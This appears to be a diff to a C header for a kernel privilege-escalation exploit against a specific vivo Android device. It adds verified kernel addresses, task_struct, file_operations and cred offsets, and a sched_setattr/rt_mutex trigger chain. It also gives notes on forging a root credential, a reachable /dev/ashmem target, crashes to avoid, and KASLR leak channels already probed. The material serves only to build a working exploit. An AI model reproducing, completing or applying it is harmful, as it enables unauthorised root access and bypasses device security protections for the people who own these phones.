@@ -22,7 +22,12 @@
 #define X27_TASK_REAL_CRED_OFF     0x850ULL /* [VERIFIED] commit_creds stlr */
 #define X27_TASK_FILES_OFF         0x860ULL /* [VERIFIED] exit_files */
 #define X27_TASK_FILES_LOCK_OFF    0x8F0ULL /* [VERIFIED] exit_files */
+#define X27_TASK_PI_LOCK_OFF       0x8F4ULL /* [VERIFIED] rt_mutex_adjust_pi: add x20,x19,#0x8f4 */
+#define X27_TASK_PI_BLOCKED_ON_OFF 0x918ULL /* [VERIFIED] chain: ldr x25,[x19,#0x918] */
 #define X27_RQ_CURR_OFF            0x8F8ULL /* [VERIFIED] __schedule (within rq) */
+#define X27_TASK_PRIO_OFF          0xA0ULL  /* [VERIFIED] chain: ldr w8,[x19,#0xa0] */
+#define X27_TASK_DL_DEADLINE_OFF   0x450ULL /* [VERIFIED] chain: ldr x11,[x19,#0x450] */
+#define X27_TASK_USAGE_OFF         0x60ULL  /* [VERIFIED] chain: add x8,x19,#0x60 (task refcount) */
 
 /* ---- files / fdtable / struct file ----------------------------------- */
 #define X27_FILES_FDT_OFF          0x20ULL  /* [VERIFIED] __alloc_fd */
@@ -36,7 +41,50 @@
 #define X27_FILE_INODE_OFF         0x20ULL  /* [VERIFIED] do_dentry_open str x21,[x19,#0x20] */
 #define X27_FILE_FOP_OFF           0x28ULL  /* [VERIFIED] __fput */
 #define X27_FILE_COUNT_OFF         0x38ULL  /* [VERIFIED] do_dup2 atomic inc */
+#define X27_FOPS_OWNER_OFF         0x00ULL  /* [VERIFIED] misc_open: ldr x0,[x8] (fops_get) */
+#define X27_FOPS_UNLOCKED_IOCTL_OFF 0x48ULL /* [VERIFIED] vfs_ioctl: ldr x8,[x8,#0x48]; NULL -> -ENOTTY */
+#define X27_FOPS_MMAP_OFF          0x58ULL  /* [VERIFIED] mmap_region: ldr x8,[x8,#0x58]; blr x8 (NO NULL CHECK) */
+#define X27_FOPS_OPEN_OFF          0x60ULL  /* [VERIFIED] misc_open: ldr x8,[x22,#0x60]; cbz -> ok */
 #define X27_FOPS_RELEASE_OFF       0x70ULL  /* [VERIFIED] __fput ldr x8,[x8,#0x70] */
+#define X27_FOPS_FSYNC_OFF         0x78ULL  /* [VERIFIED] 4.14 file_operations layout (owner..check_flags) */
+#define X27_FOPS_FASYNC_OFF        0x80ULL
+#define X27_FOPS_GET_UNMAPPED_OFF  0x98ULL  /* [VERIFIED] do_mmap: ldr x9,[x9,#0x98] */
+#define X27_FOPS_CHECK_FLAGS_OFF   0xA0ULL
+
+/* ---- struct cred (X27: sizeof == 0xB0, cred_init passes 0xb0) -------- */
+/* 4.14 layout re-verified against this vmlinux: selinux_cred_prepare uses
+ * new/old + 0x78 (kmemdup 0x18), prepare_kernel_cred/put_cred_rcu use
+ * user + 0x80, user_ns + 0x88, group_info + 0x90, rcu + 0x98.
+ * VIVO EXTENSION: cred + 0xA8 is a RELATIVE relocation to rsc_native_time
+ * (0xa06ac80) in init_cred, and the setuid-family syscall path stores the
+ * per-uid rsc bucket array there before commit_creds -- a forged root cred
+ * must carry 0xa06ac80 + slide at +0xA8 (see device-x27.md §1.5). */
+#define X27_CRED_USAGE_OFF         0x00ULL
+#define X27_CRED_UID_OFF           0x04ULL
+#define X27_CRED_SECUREBITS_OFF    0x24ULL
+#define X27_CRED_CAP_INH_OFF       0x28ULL
+#define X27_CRED_CAP_PERM_OFF      0x30ULL
+#define X27_CRED_CAP_EFF_OFF       0x38ULL
+#define X27_CRED_CAP_BSET_OFF      0x40ULL
+#define X27_CRED_CAP_AMB_OFF       0x48ULL
+#define X27_CRED_JIT_KEYRING_OFF   0x50ULL
+#define X27_CRED_SESSION_KEYRING_OFF 0x58ULL
+#define X27_CRED_PROCESS_KEYRING_OFF 0x60ULL
+#define X27_CRED_THREAD_KEYRING_OFF 0x68ULL
+#define X27_CRED_REQUEST_KEY_AUTH_OFF 0x70ULL
+#define X27_CRED_SECURITY_OFF      0x78ULL  /* SELinux/Smack task_security_struct * */
+#define X27_CRED_USER_OFF          0x80ULL
+#define X27_CRED_USER_NS_OFF       0x88ULL
+#define X27_CRED_GROUP_INFO_OFF    0x90ULL
+#define X27_CRED_RCU_OFF           0x98ULL  /* rcu_head {next, func} */
+#define X27_CRED_RSC_TIME_OFF      0xA8ULL  /* [VIVO] per-uid rsc bucket array */
+#define X27_CRED_SIZE              0xB0ULL
+#define X27_CAP_FULL               0x0000003FFFFFFFFFULL /* CAP_LAST_CAP 37 */
+#define X27_SEC_INIT_SID_KERNEL    1u       /* SECINITSID_KERNEL */
+#define X27_ROOT_USER              0xFFFFFF800A036ED0ULL /* [VERIFIED] reloc init_cred+0x80 */
+#define X27_INIT_USER_NS           0xFFFFFF800A036D18ULL /* [VERIFIED] reloc init_cred+0x88 */
+#define X27_INIT_GROUPS            0xFFFFFF800A038518ULL /* [VERIFIED] reloc init_cred+0x90 */
+#define X27_RSC_NATIVE_TIME        0xFFFFFF800A06AC80ULL /* [VERIFIED] reloc init_cred+0xA8 (rsc_native_time) */
 
 /* ---- key functions (addresses) --------------------------------------- */
 /* commit_creds has NO kallsyms entry on this vendor build; located by
@@ -56,6 +104,39 @@
 #define X27_FIND_TASK_BY_PID_NS    0xFFFFFF8008120DB8ULL
 #define X27_FUTEX_WAIT             0xFFFFFF80081D0D28ULL
 #define X27_FUTEX_LOCK_PI          0xFFFFFF80081D2198ULL
+
+/* ---- G3 trigger chain: sched_setattr -> rt_mutex_adjust_pi ----------- */
+#define X27_SCHED_SETATTR          0xFFFFFF8008138160ULL /* [VERIFIED] symbol */
+#define X27___SCHED_SETSCHEDULER   0xFFFFFF8008138180ULL /* [VERIFIED] symbol; calls rt_mutex_adjust_pi at +0x8a0 */
+#define X27_SYS_SCHED_SETATTR      0xFFFFFF8008138C80ULL /* [VERIFIED] symbol */
+#define X27_DO_SCHED_SETSCHEDULER  0xFFFFFF800813F9F8ULL /* [VERIFIED] symbol */
+#define X27_RT_MUTEX_ADJUST_PI     0xFFFFFF800817E270ULL /* [VERIFIED] only caller of the chain */
+#define X27_RT_MUTEX_ADJUST_PRIO_CHAIN 0xFFFFFF800817E320ULL /* [VERIFIED] erase @+0x308, reinsert @+0x3d0 */
+#define X27_RB_ERASE_CACHED        0xFFFFFF8009307A68ULL /* [VERIFIED] symbol */
+#define X27_RB_INSERT_COLOR_CACHED 0xFFFFFF80093078F8ULL /* [VERIFIED] symbol */
+#define X27_RB_ERASE               0xFFFFFF8009307538ULL /* [VERIFIED] symbol */
+
+/* ---- misc layer (10:x) ------------------------------------------------ */
+#define X27_MISC_MTX               0xFFFFFF800A10DAD0ULL /* [VERIFIED] misc_open mutex_lock */
+#define X27_MISC_LIST              0xFFFFFF800A10DAF8ULL /* [VERIFIED] symbol misc_list */
+#define X27_MISC_MINORS            0xFFFFFF800A504BA8ULL /* [VERIFIED] symbol misc_minors */
+#define X27_MISC_OPEN              0xFFFFFF8008656A70ULL /* [VERIFIED] symbol */
+#define X27_MISC_REGISTER          0xFFFFFF8008656760ULL /* [VERIFIED] symbol */
+#define X27_MISC_INIT              0xFFFFFF8009C47FD8ULL /* [VERIFIED] symbol */
+#define X27_TRY_MODULE_GET         0xFFFFFF80081D7588ULL /* [VERIFIED] misc_open/fops_get */
+#define X27_MODULE_PUT             0xFFFFFF80081D6920ULL /* [VERIFIED] misc_open replace_fops */
+/* /dev/ashmem: 10:57, crw-rw-rw- root root, u:object_r:ashmem_device:s0.
+ * plat_sepolicy.cil: base_typeattr_196 (all domain minus untrusted/ephemeral/
+ * isolated/mediaprovider) has { ioctl read write getattr lock append map open }
+ * on ashmem_device chr_file; shell is in domain and not in the exclusions. */
+#define X27_MISC_DEV_NODE          "/dev/ashmem"
+#define X27_MISC_DEV_MINOR         57u
+
+/* ---- VFS helpers (G3 HIT discriminator / crash traps) ---------------- */
+#define X27_VFS_IOCTL              0xFFFFFF80082F1220ULL /* unlocked_ioctl==NULL -> -ENOTTY */
+#define X27_MMAP_REGION            0xFFFFFF80082A5088ULL /* f_op->mmap NULL is BLR'd: never mmap forged fd */
+#define X27_DO_MMAP                0xFFFFFF80082A4BB0ULL
+#define X27_INIT_TASK              0xFFFFFF800A000000ULL /* init_thread_union / init_task */
 
 /* ---- pidhash ---------------------------------------------------------- */
 #define X27_PIDHASH_GOLDEN         0x61C8864680B583EBULL /* [VERIFIED] find_task_by_pid_ns */
@@ -88,8 +169,18 @@
 #define X27_DO_IP_SETSOCKOPT_FRAME 0x190ULL
 #define X27_DO_IP_COPY_BUF_OFF     0x020ULL /* do_ip_setsockopt sp+0x20 */
 
-/* ---- pending (stage 03) ---------------------------------------------- */
-/* RW alias channel, new slot table for X27 (waiter at W+0x80 overlaps the Y7s
- * F/T layout): see device-x27.md §1.1/§2. */
+/* ---- pending (static analysis, stage 03) ------------------------------ */
+/* 1. Kernel-address / stack leak: every unprivileged channel probed on the
+ *    device is closed (device-x27.md §1.4): perf_event_open EACCES
+ *    (paranoid=3), /proc/kallsyms + kptr_restrict + dmesg_restrict denied,
+ *    /proc/modules + /proc/net/* pointers zeroed, /sys/module/*/sections/*
+ *    0400 root, tracefs/debugfs denied, /proc/timer_list root-only, no
+ *    pstore, device-tree kaslr-seed denied, /dev/kmsg 0600, wchan/stat 0.
+ *    Slide + stack base (W) are therefore UNKNOWN at runtime: S2 stamp and
+ *    S3/G4 are blocked until a new leak primitive is found; only the S1
+ *    canary (no kernel pointer) can be run on device.
+ * 2. RW alias channel (item #9) still open.
+ * 3. Cred + 0xA8 (vivo rsc bucket pointer) reader not located yet.
+ */
 
 #endif /* TARGET_X27_H */
